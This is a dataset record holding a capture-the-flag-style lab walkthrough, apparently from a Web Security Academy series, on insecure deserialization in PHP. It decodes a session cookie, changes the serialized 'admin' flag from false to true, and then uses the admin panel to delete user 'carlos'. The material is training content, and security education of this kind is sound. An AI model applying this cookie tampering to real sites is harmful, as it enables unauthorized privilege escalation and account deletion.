@@ -1,0 +1,56 @@
+id: wsa/insecure-deserialization/lab-01.md
+title: Modifying serialized objects
+category: Payloads
+tool: null
+vuln_class: Insecure Deserialization
+tags:
+- wsa
+- insecure-deserialization
+source_repo: Web-Security-Academy-Series
+source_path: insecure-deserialization/lab-01.md
+source_url: https://github.com/LinuxUser255/Web-Security-Academy-Series/blob/main/insecure-deserialization/lab-01.md
+source_license: GPL-3.0-or-later
+upstream_hash: 14e6f3b735fe3a1878ff6de176a9f8a33a1d99c31be871e0d5fccdcb02de4429
+ingest_hash: 57972c321ca8538eba46957bff0cc2784a4eb724270d6b0fc89cb62300761638
+canonical: false
+flagged_for_review: false
+pending_upstream_hash: ''
+body_md: |-
+  # Modifying serialized objects
+
+  **1. Make request to**
+  ```http
+  GET /my-account
+  ```
+  </br>
+
+  **2. Edit the session cookie by decoding it in the inspector tab**
+  `session=Tzo0OiJVc2VyIjoyOntzOjg6InVzZXJuYW1lIjtzOjY6IndpZW5lciI7czo1OiJhZG1pbiI7YjowO30%3d`
+
+  </br>
+
+  **3. The decoded session cookie:**
+  ```php
+  O:4:"User":2:{s:8:"username";s:6:"wiener";s:5:"admin";b:0;}
+  ```
+  </br>
+
+  **ATTN!**
+  ```
+  Take note: the cookie is a serialized PHP object.
+  The `admin` attribute contains `b:0`, indicating the boolean value `false.`
+  Change value of `admin` attribute to `b:1`, and click "apply changes"
+  ```
+  </br>
+
+  **4. The edited session cookie:**
+  ```php
+  O:4:"User":2:{s:8:"username";s:6:"wiener";s:5:"admin";b:1;}
+  ```
+  </br>
+
+  **5. Then make request to `GET /admin`
+  And you can delete carlos from there.**
+  ```http
+  GET /admin/delete?username=carlos
+  ```
